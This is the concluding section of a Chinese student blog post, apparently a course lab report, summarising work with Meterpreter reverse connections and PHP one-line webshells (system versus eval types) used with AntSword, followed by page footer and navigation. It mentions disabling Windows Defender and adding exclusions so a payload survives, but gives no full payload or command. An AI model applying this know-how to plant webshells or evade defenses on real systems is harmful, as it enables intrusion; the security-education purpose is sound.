+<h2 id="四、总结"><a href="#四、总结" class="headerlink" title="四、总结"></a>四、总结</h2><p>这次作业把远程控制的两条主要技术路线都走了一遍。</p>
+<p>第一条是 Meterpreter。核心是”反向连接”这个思路：让被控端主动来找控制端，绕开内网和防火墙的限制。实际做下来最麻烦的不是命令本身，而是环境问题——Windows Defender 会把 payload 当木马删掉，得先关掉实时保护并加排除项；Kali 上如果不是 root 用户，<code>msfvenom</code> 写 &#x2F;root 目录会被拒绝。微步沙箱的检测结果也印证了这一点：一个没做任何免杀的原始载荷，28 个引擎里有 11 个报毒，报毒名里直接带着 Meterpreter、MsfShell 字样，说明特征码检测对这类公开载荷非常有效。</p>
+<p>第二条是一句话木马和蚁剑。这里最大的收获是搞清楚了 system 型和 eval 型木马的分工：<code>system()</code> 只能执行系统命令，适合在浏览器里用 URL 参数直接调用；蚁剑需要的是 <code>eval()</code>，因为它要传的是 PHP 代码而不是 shell 命令。课件上只给了 system 型，如果直接拿它去连蚁剑是连不上的，必须另外准备 eval 型。</p>
+<p>两条路线也有共同点：都是”先在目标上放一个能执行代码的东西，再通过某种通道把它用起来”。Meterpreter 靠的是一个 exe 和一条 TCP 反向连接，蚁剑靠的是一个 php 文件和一次 HTTP 请求，本质上都是拿到了目标的代码执行能力。</p>
+
+        </div>
+
+        
+            <section class="post-copyright">
+                
+                    <p class="copyright-item">
+                        <span>Author:</span>
+                        <span>Ye HuaiCong</span>
+                    </p>
+                
+                
+                    <p class="copyright-item">
+                        <span>Permalink:</span>
+                        <span><a href="https://yehuaicong.github.io/2026/11/27/Meterpreter%E8%BF%9C%E7%A8%8B%E6%8E%A7%E5%88%B6%E4%B8%8E%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC/">https://yehuaicong.github.io/2026/11/27/Meterpreter%E8%BF%9C%E7%A8%8B%E6%8E%A7%E5%88%B6%E4%B8%8E%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC/</a></span>
+                    </p>
+                
+                
+                    <p class="copyright-item">
+                        <span>License:</span>
+                        <span>Copyright (c) 2019 <a target="_blank" rel="noopener" href="http://creativecommons.org/licenses/by-nc/4.0/">CC-BY-NC-4.0</a> LICENSE</span>
+                    </p>
+                
+                
+                     <p class="copyright-item">
+                         <span>Slogan:</span>
+                         <span>Do you believe in <strong>DESTINY</strong>?</span>
+                     </p>
+                
+
+            </section>
+        
+        <section class="post-tags">
+            <div>
+                <span>Tag(s):</span>
+                <span class="tag">
+                    
+                    
+                        <a href="/tags/%E4%BF%A1%E6%81%AF%E5%AE%89%E5%85%A8-Metasploit-Meterpreter-msfvenom-%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC-%E8%9A%81%E5%89%91-Webshell-%E5%BE%AE%E6%AD%A5%E4%BA%91%E6%B2%99%E7%AE%B1/"># 信息安全, Metasploit, Meterpreter, msfvenom, 一句话木马, 蚁剑, Webshell, 微步云沙箱</a>
+                    
+                        
+                </span>
+            </div>
+            <div>
+                <a href="javascript:window.history.back();">back</a>
+                <span>· </span>
+                <a href="/">home</a>
+            </div>
+        </section>
+        <section class="post-nav">
+            
+                <a class="prev" rel="prev" href="/2026/12/01/EasyFileSharing%E8%BF%9C%E7%A8%8B%E6%BA%A2%E5%87%BA%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/">Easy File Sharing Web Server 7.2 远程溢出漏洞复现</a>
+            
+            
+            <a class="next" rel="next" href="/2026/11/02/Samba%E7%AC%91%E8%84%B8%E6%BC%8F%E6%B4%9E%E5%88%A9%E7%94%A8/">Samba 笑脸漏洞（CVE-2007-2447）全流程</a>
+            
+        </section>
+
+
+    </article>
+</div>
+
+            </div>
+            <footer id="footer" class="footer">
+    <div class="copyright">
+        <span>© Ye HuaiCong | Powered by <a href="https://hexo.io" target="_blank">Hexo</a> & <a href="https://github.com/Siricee/hexo-theme-Chic" target="_blank">Chic</a></span>
+    </div>
+</footer>
+
+    </div>
+</body>
+
+</html>
